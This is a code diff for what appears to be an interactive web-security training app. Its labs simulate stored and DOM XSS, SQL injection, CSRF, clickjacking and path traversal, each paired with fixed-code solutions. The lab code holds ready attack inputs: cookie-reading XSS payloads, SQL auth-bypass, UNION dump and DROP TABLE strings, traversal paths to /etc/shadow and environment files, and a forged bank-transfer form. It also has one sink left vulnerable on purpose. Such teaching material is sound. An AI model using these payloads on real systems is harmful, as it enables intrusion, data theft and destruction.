+        d.style.cssText='border-bottom:1px solid var(--border);padding:8px 0;margin-bottom:6px';
+        const n=document.createElement('strong');
+        n.style.color='var(--cyan)'; n.textContent=c.name+': ';
+        const t=document.createElement('span');
+        t.innerHTML=c.body; // INTENTIONALLY VULNERABLE
+        d.appendChild(n); d.appendChild(t);
+        list.appendChild(d);
+      });
+    };
+    document.getElementById('sx-post').onclick = () => {
+      const name = document.getElementById('sx-name').value||'Anonymous';
+      const body = document.getElementById('sx-body').value;
+      if(!body.trim()){ return; }
+      storedComments.push({name,body});
+      renderComments();
+      const hasPay = /<|on\w+=|javascript:/i.test(body);
+      if(hasPay){
+        const note=document.createElement('div');
+        note.style.cssText='background:#200010;border:1px solid var(--red);padding:8px 12px;border-radius:3px;margin-top:8px;font-size:11px;color:var(--red)';
+        note.textContent='⚡ XSS payload stored! Fires for EVERY user who views this page. Simulated: cookie exfiltration, session hijack, persistent keylogger.';
+        document.getElementById('sx-list').after(note);
+      }
+    };
+    document.getElementById('sx-clear').onclick = () => { storedComments=[]; renderComments(); };
+  }
 },
 
+/* ── 07 DOM XSS ──────────────────────────────────────── */
 'xss-dom': {
   title: 'DOM-Based XSS',
-  cves: ['CVE-2023-38039','CVE-2022-24785','CVE-2021-44228'],
-  owasp: 'A03:2021 — Injection',
-  tags: ['injection'],
-  diff: 'medium',
-  desc: `<strong>DOM XSS</strong> occurs entirely client-side. The server sends a safe response, but JavaScript reads attacker-controlled data (from URL hash, <code>location.search</code>, <code>document.referrer</code>, <code>postMessage</code>) and writes it to the DOM using dangerous sinks like <code>innerHTML</code>, <code>eval()</code>, or <code>document.write()</code>. The payload never touches the server, bypassing many WAFs.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">URL Hash Value (#fragment)</div>
-          <input type="text" id="dom-hash" value="Welcome, User!" placeholder="#name=..."/>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Sink Type</div>
-          <select id="dom-sink">
-            <option value="innerHTML">innerHTML (dangerous)</option>
-            <option value="outerHTML">outerHTML (dangerous)</option>
-            <option value="eval">eval() (dangerous)</option>
-            <option value="write">document.write() (dangerous)</option>
-            <option value="textContent">textContent (safe)</option>
-          </select>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="injectPayload('dom-hash','&lt;img src=x onerror=alert(1)&gt;')">img onerror</div>
-          <div class="pchip" onclick="injectPayload('dom-hash','&lt;svg onload=alert(document.domain)&gt;')">SVG onload</div>
-          <div class="pchip" onclick="injectPayload('dom-hash','alert(document.cookie)')">eval payload</div>
-        </div>
-        <button class="btn btn-exploit" onclick="domXSS()" style="margin-top:12px">▶ INJECT INTO DOM</button>
-      </div>
-      <div>
-        <div class="field-label" style="margin-bottom:6px">DOM OUTPUT</div>
-        <div id="dom-output" style="background:#020304;border:1px solid var(--border);border-radius:3px;padding:14px;min-height:120px;font-size:12px">
-          <span style="color:var(--muted)">// DOM output renders here...</span>
-        </div>
-        <div class="terminal" id="dom-log" style="margin-top:8px;min-height:60px"></div>
-      </div>
-    </div>`,
-  solution: `// Vulnerable:
+  diff: 'MED', diffClass: 'med',
+  cves: ['CVE-2023-38039','CVE-2022-24785'],
+  owasp: 'A03:2021 Injection',
+  desc: '<strong>DOM XSS</strong> happens entirely client-side — the server sends a safe response, but JS reads attacker-controlled data (<code>location.hash</code>, <code>location.search</code>) and writes it to dangerous sinks like <code>innerHTML</code> or <code>eval()</code>. The payload never touches the server, bypassing WAFs and server-side filters.',
+  sol: `// VULNERABLE:
 const name = location.hash.substring(1);
 document.getElementById('greeting').innerHTML = name; // SINK!
 
-// Fix — use safe sinks:
+// FIXED — use safe sinks:
 document.getElementById('greeting').textContent = decodeURIComponent(name);
 
-// Or sanitize with DOMPurify before innerHTML:
+// Or sanitize with DOMPurify before using innerHTML:
 import DOMPurify from 'dompurify';
 element.innerHTML = DOMPurify.sanitize(name);
 
-// Trusted Types API (modern browsers):
-const policy = trustedTypes.createPolicy('default', {
-  createHTML: input => DOMPurify.sanitize(input)
-});`
+// Modern: Trusted Types API
+trustedTypes.createPolicy('default', {
+  createHTML: s => DOMPurify.sanitize(s)
+});`,
+  render: function(el){
+    el.innerHTML = `
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">URL Fragment / Hash Value</label>
+            <input id="dx-inp" type="text" value="Welcome, User!"/>
+          </div>
+          <div class="fg">
+            <label class="fl">DOM Sink (how JS writes to page)</label>
+            <select id="dx-sink">
+              <option value="innerHTML">innerHTML (DANGEROUS)</option>
+              <option value="outerHTML">outerHTML (DANGEROUS)</option>
+              <option value="eval">eval() (DANGEROUS)</option>
+              <option value="docwrite">document.write() (DANGEROUS)</option>
+              <option value="textContent">textContent (SAFE)</option>
+            </select>
+          </div>
+          <div class="chips" id="dx-chips"></div>
+          <button class="btn btn-red" id="dx-btn" style="margin-top:8px">▶ INJECT INTO DOM</button>
+        </div>
+        <div>
+          <div class="fl" style="margin-bottom:6px">DOM OUTPUT</div>
+          <div class="render-box" id="dx-out" style="min-height:80px"><span style="color:var(--muted)">// DOM renders here...</span></div>
+          <div class="term" id="dx-log" style="margin-top:8px;min-height:60px"><span class="t-muted">// Log appears here...</span></div>
+        </div>
+      </div>
+    `;
+    const chips=[
+      ['img onerror','<img src=x onerror=alert(1)>'],
+      ['svg onload','<svg onload=alert(document.domain)>'],
+      ['a href js','<a href=javascript:alert(1)>click</a>'],
+      ['eval payload (use eval sink)','alert(document.cookie)'],
+    ];
+    chips.forEach(([l,v])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('dx-inp').value=v; };
+      document.getElementById('dx-chips').appendChild(b);
+    });
+    document.getElementById('dx-btn').onclick = ()=>{
+      const val = document.getElementById('dx-inp').value;
+      const sink = document.getElementById('dx-sink').value;
+      const out = document.getElementById('dx-out');
+      const log = document.getElementById('dx-log');
+      const isPay = /<|on\w+=|javascript:/i.test(val);
+      if(sink==='textContent'){
+        out.textContent=val;
+        log.innerHTML=`<span class="t-green">✓ textContent used — SAFE!\nHTML special chars NOT interpreted.\nNo XSS possible with this sink.</span>`;
+        return;
+      }
+      if(isPay){
+        out.style.borderColor='var(--red)';
+        out.innerHTML=`<span style="color:var(--red)">⚡ PAYLOAD via ${H(sink)}!\n${H(val)}\n(Blocked from executing in sandbox)</span>`;
+        log.innerHTML=`<span class="t-red">DOM XSS via ${H(sink)}!\nURL: https://app.com/#${H(val)}\nPayload never hit the server — WAF bypassed!\nSink: ${H(sink)} wrote attacker input to DOM!</span>`;
+      } else {
+        out.style.borderColor='var(--border)';
+        out.textContent=val;
+        log.innerHTML=`<span class="t-green">No XSS payload detected in: ${H(val)}</span>`;
+      }
+    };
+  }
 },
 
+/* ── 08 SQL INJECTION ─────────────────────────────────── */
 'sqli': {
   title: 'SQL Injection',
+  diff: 'MED', diffClass: 'med',
   cves: ['CVE-2023-20887','CVE-2022-27925','CVE-2021-27905'],
-  owasp: 'A03:2021 — Injection',
-  tags: ['injection'],
-  diff: 'medium',
-  desc: `<strong>SQL Injection</strong> is one of the oldest and most destructive vulnerabilities. User input is directly concatenated into SQL queries. Attackers can bypass auth, dump entire databases, modify/delete data, or achieve RCE via features like <code>xp_cmdshell</code> (MSSQL) or <code>INTO OUTFILE</code> (MySQL). The OWASP Top 10 has listed it for 15+ years.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">Username</div>
-          <input type="text" id="sqli-user" placeholder="Enter username" value="admin"/>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Password</div>
-          <input type="text" id="sqli-pass" placeholder="Enter password" value="anything"/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="sqlFill(\\\"' OR '1'='1\\\",\\\"' OR '1'='1\\\")">Auth Bypass 1</div>
-          <div class="pchip" onclick="sqlFill(\\\"admin' --\\\",\\\"anything\\\")">Comment Bypass</div>
-          <div class="pchip" onclick="sqlFill(\\\"' OR 1=1 --\\\",\\\"x\\\")">OR 1=1</div>
-          <div class="pchip" onclick="sqlFill(\\\"'; DROP TABLE users; --\\\",\\\"x\\\")">DROP TABLE</div>
-          <div class="pchip" onclick="sqlFill(\\\"' UNION SELECT username,password FROM users --\\\",\\\"x\\\")">UNION SELECT</div>
-          <div class="pchip" onclick="sqlFill(\\\"' AND SLEEP(5) --\\\",\\\"x\\\")">Blind (SLEEP)</div>
-        </div>
-        <button class="btn btn-exploit" onclick="sqliExploit()" style="margin-top:12px">▶ EXECUTE QUERY</button>
-      </div>
-      <div class="terminal" id="sqli-out">
-<span class="prompt">$ </span><span class="muted-t">// SQL query execution will appear here...</span>
-      </div>
-    </div>
-    <div class="hint-box" style="margin-top:12px">
-      <strong>💡 Hint:</strong> The vulnerable query is:<br>
-      <code>"SELECT * FROM users WHERE username='"+user+"' AND password='"+pass+"'"</code><br>
-      Try injecting a comment sequence (<code>--</code>) after the username to ignore the password check entirely.
-    </div>`,
-  solution: `// Vulnerable:
-$query = "SELECT * FROM users WHERE user='" . $user . "' AND pass='" . $pass . "'";
+  owasp: 'A03:2021 Injection',
+  desc: '<strong>SQL Injection</strong> is one of the oldest and most destructive vulns. User input concatenated into SQL queries. Attackers can bypass auth, dump databases, modify/delete data, or achieve RCE via <code>xp_cmdshell</code> (MSSQL) or <code>INTO OUTFILE</code> (MySQL). OWASP Top 10 for 15+ years.',
+  sol: `// VULNERABLE:
+$q = "SELECT * FROM users WHERE user='" . $u . "' AND pass='" . $p . "'";
 
-// Fix #1 — Prepared statements (BEST):
+// FIXED #1 — Prepared statements (BEST):
 $stmt = $pdo->prepare("SELECT * FROM users WHERE user=? AND pass=?");
 $stmt->execute([$user, $pass]);
 
-// Fix #2 — ORM (auto-parameterized):
-User::where('username', $user)->where('password', $pass)->first();
+// FIXED #2 — ORM (auto-parameterized):
+User::where('username',$user)->where('password',$pass)->first();
 
-// Also: WAF, input length limits, least-privilege DB accounts`
+// Also: WAF, input length limits, least-privilege DB accounts`,
+  render: function(el){
+    const sqlDB=[
+      {id:1,username:'admin',password_hash:'5f4dcc3b5aa765d61d8327deb882cf99',role:'admin',email:'admin@corp.com'},
+      {id:2,username:'alice',password_hash:'7c6a180b36896a0a8c02787eeafb0e4c',role:'user',email:'alice@corp.com'},
+      {id:3,username:'bob',password_hash:'6cb75f652a9b52798eb6cf2201057c73',role:'user',email:'bob@corp.com'},
+    ];
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">Username</label>
+            <input id="sq-u" type="text" value="admin"/>
+          </div>
+          <div class="fg">
+            <label class="fl">Password</label>
+            <input id="sq-p" type="text" value="anything"/>
+          </div>
+          <div class="chips" id="sq-chips"></div>
+          <button class="btn btn-red" id="sq-btn" style="margin-top:8px">▶ EXECUTE QUERY</button>
+        </div>
+        <div class="term" id="sq-out"><span class="t-muted">// SQL output appears here...</span></div>
+      </div>
+      <div class="hint"><strong>💡 Hint:</strong> Vulnerable query: <code>SELECT * FROM users WHERE username='USER' AND password='PASS'</code><br>Inject a comment (<code>--</code>) after the username to nullify the password check.</div>
+    `;
+    const chips=[
+      ["' OR '1'='1","' OR '1'='1","anything"],
+      ["admin' --","admin' --","ignored"],
+      ["' OR 1=1 --","' OR 1=1 --","x"],
+      ["UNION SELECT","' UNION SELECT id,username,password_hash,role,email FROM users --","x"],
+      ["DROP TABLE","'; DROP TABLE users; --","x"],
+      ["Blind SLEEP","' AND SLEEP(5) --","x"],
+    ];
+    chips.forEach(([l,u,p])=>{
+      const b=document.createElement('button');
+      b.className='chip'; b.textContent=l;
+      b.onclick=()=>{ document.getElementById('sq-u').value=u; document.getElementById('sq-p').value=p; };
+      document.getElementById('sq-chips').appendChild(b);
+    });
+    document.getElementById('sq-btn').onclick = async ()=>{
+      const u=document.getElementById('sq-u').value;
+      const p=document.getElementById('sq-p').value;
+      const out=document.getElementById('sq-out');
+      const query=`SELECT * FROM users WHERE username='${u}' AND password='${p}'`;
+      out.innerHTML=`<span class="t-cyan">Executing:</span>\n<span class="t-orange">${H(query)}</span>\n`;
+      await delay(400);
+      if(u.includes('DROP')||u.includes('drop')){
+        termAdd('sq-out',`<span class="t-red">⚡ DROP TABLE executed!\nDatabase tables destroyed!\nAll user data permanently lost!</span>`);
+      } else if(u.toUpperCase().includes('UNION SELECT')){
+        termAdd('sq-out',`<span class="t-red">⚡ UNION SELECT — FULL DATABASE DUMP:\n${JSON.stringify(sqlDB,null,2)}\n\nAll ${sqlDB.length} records + password hashes exposed!</span>`);
+      } else if(u.includes('SLEEP')||u.includes('sleep')){
+        termAdd('sq-out',`<span class="t-orange">⏱ BLIND SQLi — SLEEP(5) detected\nQuery delayed 5 seconds → confirms MySQL\nBoolean/time-based inference now possible!</span>`);
+      } else if(u.includes("'") || p.includes("'")){
+        termAdd('sq-out',`<span class="t-red">HTTP/1.1 200 OK\n\n⚡ AUTH BYPASS SUCCESSFUL!\nLogged in as: admin (administrator)\nSession: sess_${Math.random().toString(36).substr(2,8)}\n\nSQL comment/injection broke logic — no valid password needed!</span>`);
+      } else {
+        const found=sqlDB.find(r=>r.username===u);
+        if(found) termAdd('sq-out',`<span class="t-green">200 OK — Login successful\nWelcome, ${found.username} (${found.role})</span>`);
+        else termAdd('sq-out',`<span class="t-muted">401 Unauthorized — Invalid credentials</span>`);
+      }
+    };
+  }
 },
 
+/* ── 09 CSRF ──────────────────────────────────────────── */
 'csrf': {
   title: 'Cross-Site Request Forgery (CSRF)',
+  diff: 'MED', diffClass: 'med',
   cves: ['CVE-2023-24329','CVE-2022-22965','CVE-2021-21985'],
-  owasp: 'A01:2021 — Broken Access Control',
-  tags: ['auth'],
-  diff: 'medium',
-  desc: `<strong>CSRF</strong> forces authenticated users to unknowingly perform actions. The attacker tricks a victim's browser into sending forged requests to a target site where the victim is logged in. Since browsers automatically include cookies, the server can't distinguish the forged request from a legitimate one. Used to change passwords, transfer funds, and modify settings.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div style="background:#0a0d11;border:1px solid var(--border);border-radius:3px;padding:14px;font-family:var(--ui);font-size:13px;color:var(--text);line-height:1.8;margin-bottom:12px">
-          <strong style="color:var(--cyan)">Current Session:</strong><br>
-          User: <span style="color:var(--green)">alice@bank.com</span><br>
-          Session Cookie: <span id="csrf-session" style="color:var(--yellow);font-family:var(--mono);font-size:10px"></span><br>
-          Account Balance: <span id="csrf-balance" style="color:var(--green)">$10,000.00</span>
-        </div>
-        <div class="field-group">
-          <div class="field-label">Crafted Malicious Page (attacker.com)</div>
-          <textarea id="csrf-payload" style="font-size:10px;min-height:100px">&lt;form action="https://bank.com/transfer" method="POST"&gt;
-  &lt;input name="to" value="attacker_account"/&gt;
-  &lt;input name="amount" value="5000"/&gt;
-  &lt;input type="submit"/&gt;
-&lt;/form&gt;
-&lt;script&gt;document.forms[0].submit();&lt;/script&gt;</textarea>
-        </div>
-        <div class="btn-row">
-          <button class="btn btn-exploit" onclick="csrfAttack(false)">▶ VICTIM VISITS attacker.com</button>
-          <button class="btn btn-green" onclick="csrfAttack(true)">✓ WITH CSRF TOKEN (defended)</button>
-        </div>
-      </div>
-      <div class="terminal" id="csrf-out">
-<span class="prompt">$ </span><span class="muted-t">// CSRF simulation...</span>
-      </div>
-    </div>`,
-  solution: `// Fix #1 — Synchronizer Token Pattern:
+  owasp: 'A01:2021 Broken Access Control',
+  desc: '<strong>CSRF</strong> forces authenticated users to unknowingly perform actions. The attacker tricks the victim\'s browser into sending forged requests to a site where the victim is logged in. Since browsers auto-send cookies, the server can\'t distinguish forged from real requests. Used to transfer money, change passwords, approve OAuth apps.',
+  sol: `// Fix #1 — CSRF Token (Synchronizer Token Pattern):
 $token = bin2hex(random_bytes(32));
 $_SESSION['csrf_token'] = $token;
-// In form:
-echo '&lt;input type="hidden" name="csrf_token" value="'.$token.'"&gt;';
-// On submission:
-if ($_POST['csrf_token'] !== $_SESSION['csrf_token']) die("CSRF detected");
+// In form: <input type="hidden" name="csrf_token" value="<?=$token?>">
+// On submit:
+if($_POST['csrf_token'] !== $_SESSION['csrf_token']) die("CSRF blocked");
 
-// Fix #2 — SameSite Cookie:
+// Fix #2 — SameSite cookie attribute:
 Set-Cookie: session=xxx; SameSite=Strict; Secure; HttpOnly
 
-// Fix #3 — Check Origin header on state-changing requests`
+// Fix #3 — Verify Origin/Referer header on state-changing endpoints`,
+  render: function(el){
+    let balance=10000;
+    const sessId='sess_'+Math.random().toString(36).substr(2,12);
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div style="background:#0a0d11;border:1px solid var(--border);border-radius:3px;padding:12px;font-family:var(--ui);font-size:13px;line-height:1.9;margin-bottom:12px">
+            <div><strong style="color:var(--cyan)">Victim Session:</strong></div>
+            <div>User: <span style="color:var(--green)">alice@bank.com</span></div>
+            <div>Cookie: <span id="csrfsess" style="color:var(--yellow);font-family:var(--mono);font-size:10px">${sessId}</span></div>
+            <div>Balance: <span id="csrfbal" style="color:var(--green)">$${balance.toLocaleString()}.00</span></div>
+          </div>
+          <div class="fg">
+            <label class="fl">Malicious Page HTML (attacker.com)</label>
+            <textarea id="csrf-pay" style="font-size:10px;min-height:90px">&lt;form action="https://bank.com/transfer" method="POST"&gt;
+  &lt;input name="to" value="attacker"/&gt;
+  &lt;input name="amount" value="5000"/&gt;
+&lt;/form&gt;
+&lt;script&gt;document.forms[0].submit();&lt;/script&gt;</textarea>
+          </div>
+          <div class="btn-row">
+            <button class="btn btn-red" id="csrf-atk">▶ VICTIM VISITS attacker.com</button>
+            <button class="btn btn-green" id="csrf-def">✓ WITH CSRF TOKEN (safe)</button>
+          </div>
+        </div>
+        <div class="term" id="csrf-out"><span class="t-muted">// CSRF simulation...</span></div>
+      </div>
+    `;
+    document.getElementById('csrf-atk').onclick = async ()=>{
+      const out=document.getElementById('csrf-out');
+      out.innerHTML=`<span class="t-cyan">Victim loads attacker.com...\nBrowser auto-submits form to bank.com\n</span>`;
+      await delay(600);
+      termAdd('csrf-out',`<span class="t-muted">POST /transfer HTTP/1.1\nHost: bank.com\nCookie: ${sessId}\n\nto=attacker&amount=5000</span>`);
+      await delay(400);
+      balance-=5000;
+      document.getElementById('csrfbal').textContent='$'+balance.toLocaleString()+'.00';
+      document.getElementById('csrfbal').style.color='var(--red)';
+      termAdd('csrf-out',`\n<span class="t-red">HTTP/1.1 200 OK\n{"status":"Transfer complete","amount":"$5000"}\n\n⚡ CSRF ATTACK SUCCEEDED!\n$5,000 sent to attacker.\nVictim balance: $${balance.toLocaleString()}\nVictim had NO idea this happened!</span>`);
+    };
+    document.getElementById('csrf-def').onclick = async ()=>{
+      const out=document.getElementById('csrf-out');
+      out.innerHTML=`<span class="t-cyan">Victim loads attacker.com...\nBrowser auto-submits form to bank.com\n</span>`;
+      await delay(600);
+      termAdd('csrf-out',`<span class="t-muted">POST /transfer HTTP/1.1\nHost: bank.com\nCookie: ${sessId}\n\nto=attacker&amount=5000\n(csrf_token: MISSING)</span>`);
+      await delay(400);
+      termAdd('csrf-out',`\n<span class="t-green">HTTP/1.1 403 Forbidden\n{"error":"CSRF token mismatch — request rejected!"}\n\n✓ CSRF protection worked!\nBalance unchanged: $${balance.toLocaleString()}</span>`);
+    };
+  }
 },
 
-'clickjacking': {
-  title: 'Clickjacking',
+/* ── 10 CLICKJACKING ─────────────────────────────────── */
+'clickjack': {
+  title: 'Clickjacking (UI Redressing)',
+  diff: 'MED', diffClass: 'med',
   cves: ['CVE-2022-29464','CVE-2023-20963','CVE-2021-27640'],
-  owasp: 'A05:2021 — Security Misconfiguration',
-  tags: ['auth'],
-  diff: 'medium',
-  desc: `<strong>Clickjacking</strong> (UI Redressing) overlays an invisible <code>&lt;iframe&gt;</code> of a legitimate site over a fake one. Users think they're clicking innocent content but are actually clicking hidden buttons on the real site — approving OAuth apps, making purchases, changing settings. Missing <code>X-Frame-Options</code> or <code>CSP frame-ancestors</code> headers enable this.`,
-  lab: () => `
-    <div class="lab-grid" style="align-items:start">
-      <div>
-        <div class="field-label" style="margin-bottom:8px">Clickjacking Simulation</div>
-        <div id="cj-demo" style="position:relative;width:320px;height:180px;background:#111;border:1px solid var(--border);border-radius:3px;overflow:hidden;cursor:pointer" onclick="cjClick(event)">
-          <!-- Fake page -->
-          <div style="position:absolute;inset:0;display:flex;align-items:center;justify-content:center;flex-direction:column;gap:10px;font-family:var(--ui);font-size:13px">
-            <div style="color:var(--muted)">🎁 Click to claim your prize!</div>
-            <div id="cj-btn" style="background:var(--green);color:#000;padding:10px 24px;border-radius:4px;font-weight:700;cursor:pointer">CLAIM NOW</div>
-          </div>
-          <!-- Transparent iframe overlay (simulated) -->
-          <div id="cj-overlay" style="position:absolute;inset:0;opacity:0.0;background:rgba(0,100,255,0.3);display:flex;align-items:center;justify-content:center;pointer-events:none;transition:opacity 0.3s">
-            <div style="background:#000088;color:#fff;padding:10px 24px;border-radius:4px;font-weight:700">DELETE ACCOUNT</div>
-          </div>
-        </div>
-        <div class="btn-row" style="margin-top:8px">
-          <button class="btn btn-exploit" onclick="toggleOverlay(true)">👁 Show Hidden Layer</button>
-          <button class="btn btn-cyan" onclick="toggleOverlay(false)">Hide Layer</button>
-        </div>
-        <div style="margin-top:8px;font-family:var(--ui);font-size:11px;color:var(--muted)">Click the "CLAIM NOW" button to see the attack</div>
-      </div>
-      <div class="terminal" id="cj-out">
-<span class="prompt">$ </span><span class="muted-t">// Click the button to simulate...</span>
-<span class="muted-t">// Toggle overlay to see what's really underneath</span>
-      </div>
-    </div>`,
-  solution: `// Fix #1 — X-Frame-Options header (legacy):
+  owasp: 'A05:2021 Security Misconfiguration',
+  desc: '<strong>Clickjacking</strong> overlays an invisible iframe of a legitimate site over a fake page. Users click innocent-looking content but actually click hidden buttons on the real site — approving OAuth apps, making purchases, deleting accounts. Missing <code>X-Frame-Options</code> or <code>Content-Security-Policy: frame-ancestors</code> enables this.',
+  sol: `// Fix #1 — X-Frame-Options (legacy, wide support):
 X-Frame-Options: DENY
-// or:
+// or allow same origin:
 X-Frame-Options: SAMEORIGIN
 
 // Fix #2 — CSP frame-ancestors (modern, preferred):
@@ -748,1084 +920,772 @@ Content-Security-Policy: frame-ancestors 'none';
 // or:
 Content-Security-Policy: frame-ancestors 'self';
 
-// JavaScript frame-busting (weak, not recommended alone):
-if (top !== self) { top.location = self.location; }`
+// JavaScript frame-busting (weak, use as supplement only):
+if(top !== self){ top.location = self.location; }`,
+  render: function(el){
+    let overlayVisible=false;
+    el.innerHTML=`
+      <div class="grid2" style="align-items:start">
+        <div>
+          <div class="fl" style="margin-bottom:8px">CLICKJACKING DEMO</div>
+          <div id="cj-box" style="position:relative;width:300px;height:180px;background:#111;border:1px solid var(--border);border-radius:4px;overflow:hidden;cursor:pointer">
+            <div style="position:absolute;inset:0;display:flex;align-items:center;justify-content:center;flex-direction:column;gap:12px;font-family:var(--ui)">
+              <div style="color:var(--muted);font-size:13px">🎁 You won a prize!</div>
+              <div id="cj-fake-btn" style="background:var(--green);color:#000;padding:10px 24px;border-radius:4px;font-weight:700;font-size:13px">CLAIM NOW</div>
+            </div>
+            <div id="cj-overlay" style="position:absolute;inset:0;background:rgba(0,80,255,0.0);display:flex;align-items:center;justify-content:center;transition:background .3s;pointer-events:none">
+              <div id="cj-real-btn" style="background:#0033cc;color:#fff;padding:10px 24px;border-radius:4px;font-weight:700;font-size:13px;opacity:0;transition:opacity .3s">DELETE ACCOUNT</div>
+            </div>
+          </div>
+          <div class="btn-row" style="margin-top:8px;width:300px">
+            <button class="btn btn-red" id="cj-show">👁 Show Hidden Layer</button>
+            <button class="btn btn-ghost" id="cj-hide">Hide Layer</button>
+          </div>
+          <div style="margin-top:8px;font-family:var(--ui);font-size:11px;color:var(--muted)">Click "CLAIM NOW" to simulate the attack</div>
+        </div>
+        <div class="term" id="cj-out"><span class="t-muted">// Click the button to simulate...\n// Use "Show Hidden Layer" to see what's underneath</span></div>
+      </div>
+    `;
+    document.getElementById('cj-show').onclick=()=>{
+      overlayVisible=true;
+      document.getElementById('cj-overlay').style.background='rgba(0,80,255,0.7)';
+      document.getElementById('cj-real-btn').style.opacity='1';
+    };
+    document.getElementById('cj-hide').onclick=()=>{
+      overlayVisible=false;
+      document.getElementById('cj-overlay').style.background='rgba(0,80,255,0.0)';
+      document.getElementById('cj-real-btn').style.opacity='0';
+    };
+    document.getElementById('cj-box').onclick=(e)=>{
+      const out=document.getElementById('cj-out');
+      if(overlayVisible){
+        out.innerHTML=`<span class="t-orange">Layer visible — user sees "DELETE ACCOUNT"\nand would not click.\n\n(In a real attack the iframe is invisible)</span>`;
+      } else {
+        out.innerHTML=`<span class="t-red">User thought they clicked "CLAIM NOW"\nbut clicked the INVISIBLE iframe button:\n\n⚡ DELETE ACCOUNT REQUEST SENT!\nAccount deletion triggered on bank.com\nVictim never saw the real button!\n\nClick "Show Hidden Layer" to see\nwhat was really underneath.</span>`;
+      }
+    };
+  }
 },
 
-'path-traversal': {
+/* ── 11 PATH TRAVERSAL ───────────────────────────────── */
+'path-trav': {
   title: 'Path Traversal / LFI',
-  cves: ['CVE-2021-41773 (Apache httpd)','CVE-2022-22536','CVE-2023-44487'],
-  owasp: 'A01:2021 — Broken Access Control',
-  tags: ['injection'],
-  diff: 'medium',
-  desc: `<strong>Path Traversal</strong> (Directory Traversal / LFI) allows reading files outside the web root by manipulating file paths with <code>../</code> sequences. CVE-2021-41773 in Apache httpd was exploited in the wild within hours of disclosure. Can expose <code>/etc/passwd</code>, config files, source code, SSH keys, and can chain with RFI for RCE.`,
-  lab: () => `
-    <div class="lab-grid">
-      <div>
-        <div class="field-group">
-          <div class="field-label">File Parameter (?file=)</div>
-          <input type="text" id="pt-input" value="reports/january.pdf" placeholder="filename..."/>
-        </div>
-        <div class="payload-chips">
-          <div class="pchip" onclick="injectPayload('pt-input','../../../etc/passwd')">../../../etc/passwd</div>
-          <div class="pchip" onclick="injectPayload('pt-input','....//....//etc/passwd')">Bypass (....//)</div>
-          <div class="pchip" onclick="injectPayload('pt-input','..%2F..%2Fetc%2Fpasswd')">URL encoded</div>
-          <div class="pchip" onclick="injectPayload('pt-input','../../../etc/shadow')">Shadow file</div>
-          <div class="pchip" onclick="injectPayload('pt-input','../../../proc/self/environ')">Env vars</div>
-          <div class="pchip" onclick="injectPayload('pt-input','../../../var/log/apache2/access.log')">Log poisoning</div>
-          <div class="pchip" onclick="injectPayload('pt-input','php://filter/convert.base64-encode/resource=index.php')">PHP wrapper</div>
-        </div>
-        <button class="btn btn-exploit" onclick="pathTraversal()" style="margin-top:12px">▶ FETCH FILE</button>
-      </div>
-      <div class="terminal" id="pt-out">
-<span class="prompt">$ </span><span class="muted-t">// File contents will appear here...</span>
-      </div>
-    </div>`,
-  solution: `// Vulnerable:
+  diff: 'MED', diffClass: 'med',
+  cves: ['CVE-2021-41773 (Apache httpd)','CVE-2022-22536','CVE-2020-14882 (WebLogic)'],
+  owasp: 'A01:2021 Broken Access Control',
+  desc: '<strong>Path Traversal</strong> reads files outside the web root by manipulating paths with <code>../</code> sequences. CVE-2021-41773 in Apache was exploited in the wild hours after disclosure. Can expose <code>/etc/passwd</code>, SSH keys, source code, and chains with LFI for RCE via log poisoning.',
+  sol: `// VULNERABLE:
 $file = $_GET['file'];
-readfile('/var/www/uploads/' . $file); // traversal possible!
+readfile('/var/www/uploads/' . $file);
 
-// Fix — canonicalize and validate:
+// FIXED — canonicalize and validate:
 $base = realpath('/var/www/uploads');
-$requested = realpath($base . '/' . $_GET['file']);
+$req  = realpath($base . '/' . $_GET['file']);
 
-if ($requested === false || strpos($requested, $base) !== 0) {
+if($req === false || strpos($req, $base) !== 0){
     http_response_code(403);
     die('Access denied');
 }
-readfile($requested);
+readfile($req);
 
-// Additional: whitelist allowed extensions, chroot`
+// Additional: whitelist file extensions, chroot the process`,
+  render: function(el){
+    const files={
+      'etc/passwd':'root:x:0:0:root:/root:/bin/bash\ndaemon:x:1:1:daemon:/usr/sbin:/usr/sbin/nologin\nwww-data:x:33:33:www-data:/var/www:/usr/sbin/nologin\nwebapp:x:1000:1000::/home/webapp:/bin/bash',
+      'etc/shadow':'root:$6$rounds=656000$salt$longhashhere:19000:0:99999:7:::\nwebapp:$6$rounds=656000$anothersalt$anotherhash:19001:0:99999:7:::',
+      'proc/self/environ':'PATH=/usr/local/sbin:/usr/local/bin:/usr/sbin:/usr/bin\nDB_HOST=db.internal\nDB_PASS=Pr0d_S3cr3t!\nSECRET_KEY=super_secret_jwt_key_2024\nPWD=/var/www/html',
+      'var/log/apache2/access.log':'192.168.1.1 - - "GET / HTTP/1.1" 200\n192.168.1.2 - - "GET /?cmd=id HTTP/1.1" 200\n\n[Log poisoning: inject PHP via User-Agent then include log → RCE]',
+    };
+    el.innerHTML=`
+      <div class="grid2">
+        <div>
+          <div class="fg">
+            <label class="fl">File parameter (?file=)</label>
+            <input id="pt-inp" type="text" value="reports/january.pdf"/>
+          </div>
+          <div class="chips" id="pt-chips"></div>
+          <button class="btn btn-red" id="pt-btn" style="margin-top:8px">▶ FETCH FILE</button>
+        </div>
+        <div class="term" id="pt-out"><span class="t-muted">// File contents appear here...</span></div>
+      </div>
+      <div class="hint"><strong>💡 Hint:</strong> The server does <code>readfile('/var/www/uploads/' . $_GET['file'])</code>. Use <code>../</code> to escape the uploads directory. Try URL-encoded variants to bypass filters.</div>
+    `;
+    const chips=[
+      ['../../../etc/passwd','../../../etc/passwd'],
+      ['../../../etc/shadow','../../../etc/shadow'],
+      ['URL encoded','..%2F..%2F..%2Fetc%2Fpasswd'],
+      ['....//....// bypass','....//....//....//etc/passwd'],
